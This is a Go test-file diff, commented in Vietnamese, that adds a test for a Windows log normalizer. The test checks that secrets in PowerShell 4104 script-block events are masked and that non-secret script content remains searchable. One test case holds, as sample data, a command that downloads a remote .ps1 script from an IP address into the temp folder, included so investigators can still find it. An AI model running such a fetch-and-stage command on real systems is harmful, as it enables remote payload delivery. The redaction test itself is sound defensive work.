@@ -4,6 +4,7 @@ import (
 	"net/netip"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/google/go-cmp/cmp"
 
@@ -152,6 +153,79 @@ func TestProcess_SysmonRegistryPassword_T39(t *testing.T) {
 		tail := tt.value[strings.LastIndexByte(tt.value, '\\')+1:]
 		if got := !strings.Contains(all, tail); got != tt.hidden {
 			t.Errorf("%s: che = %t, muốn %t", tt.name, got, tt.hidden)
+		}
+	}
+}
+
+// scriptBlock là một sự kiện 4104 (PowerShell Script Block Logging) với đoạn script đã thoát XML đặt vào ScriptBlockText.
+func scriptBlock(script string) string {
+	return "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-PowerShell'/>" +
+		"<EventID>4104</EventID><TimeCreated SystemTime='2026-12-30T03:00:00.000Z'/><Channel>Microsoft-Windows-PowerShell/Operational</Channel>" +
+		"<Computer>WIN-01</Computer></System><EventData><Data Name='ScriptBlockText'>" + script + "</Data>" +
+		"<Data Name='ScriptBlockId'>5d0c1b2a</Data></EventData></Event>"
+}
+
+// TestTrial_PowerShellScript_T39 đi qua đúng đường của normalizer với parser windows (thứ mẫu Fluent Bit khai): nội dung
+// script của sự kiện 4104 nằm ở unmapped để tìm được, và những cách viết mật khẩu quen của PowerShell bị che ở cả ba chỗ
+// lưu (dòng gốc, ocsf_json, unmapped). Che chạy trên XML thô, nên mỗi ca cũng đòi sự kiện vẫn đọc được: chỗ che không
+// được ăn qua thẻ. Ca "biến và biểu thức" đòi ngược lại: thứ không phải bí mật phải còn nguyên để điều tra đọc được.
+func TestTrial_PowerShellScript_T39(t *testing.T) {
+	t.Parallel()
+	src, err := content.Parsers.ReadFile("parsers/windows.yaml")
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, tt := range []struct {
+		name, script string
+		hidden, kept []string
+	}{
+		{
+			name: "nội dung script tìm được", script: "Invoke-WebRequest http://203.0.113.9/a.ps1 -OutFile $env:TEMP\\a.ps1",
+			kept: []string{"Invoke-WebRequest", "203.0.113.9"},
+		},
+		{
+			name: "phép gán, bước che chung", script: "$password = \"s3cret-gan\"\n$apiKey='s3cret-khoa'",
+			hidden: []string{"s3cret-gan", "s3cret-khoa"},
+		},
+		{
+			name: "một dấu gạch, không nháy", script: "New-Thing -Name an -Password s3cret-tran -Force",
+			hidden: []string{"s3cret-tran"}, kept: []string{"-Force"},
+		},
+		{
+			name:   "một dấu gạch, nháy viết thẳng và thành thực thể",
+			script: "Connect-Thing -Password \"s3cret thang\" -Token &apos;s3cret-don&apos; -ApiKey &quot;s3cret kep&quot; -Quiet",
+			hidden: []string{"s3cret thang", "s3cret-don", "s3cret kep"}, kept: []string{"-Quiet"},
+		},
+		{
+			name: "ConvertTo-SecureString", script: "ConvertTo-SecureString &quot;s3cret-secure&quot; -AsPlainText -Force; " +
+				"ConvertTo-SecureString -String 's3cret-ba' -AsPlainText",
+			hidden: []string{"s3cret-secure", "s3cret-ba"}, kept: []string{"-AsPlainText"},
+		},
+		{
+			name: "biến và biểu thức", script: "Set-Thing -Password $cred -Token (Get-Secret x) -Secret -Verbose",
+			kept: []string{"$cred", "Get-Secret", "-Verbose"},
+		},
+	} {
+		got, err := normalize.Trial(t.Context(), src, time.UTC, time.Date(2026, 12, 30, 12, 0, 0, 0, time.UTC),
+			[][]byte{[]byte(scriptBlock(tt.script))})
+		if err != nil {
+			t.Fatalf("%s: %v", tt.name, err)
+		}
+		ev := got[0].Event
+		if ev == nil || ev.GetParseError() != "" || ev.GetClassUid() != 0 || ev.GetColumns().GetDeviceHostname() != "WIN-01" ||
+			!strings.Contains(ev.GetUnmappedJson(), `"ScriptBlockText"`) {
+			t.Fatalf("%s: sự kiện sai: %+v", tt.name, ev)
+		}
+		all := string(ev.GetRawData()) + string(ev.GetOcsfJson()) + ev.GetUnmappedJson()
+		for _, secret := range tt.hidden {
+			if strings.Contains(all, secret) {
+				t.Errorf("%s: %q còn trong sự kiện", tt.name, secret)
+			}
+		}
+		for _, keep := range tt.kept {
+			if !strings.Contains(ev.GetUnmappedJson(), keep) {
+				t.Errorf("%s: %q không còn ở unmapped: %s", tt.name, keep, ev.GetUnmappedJson())
+			}
 		}
 	}
 }
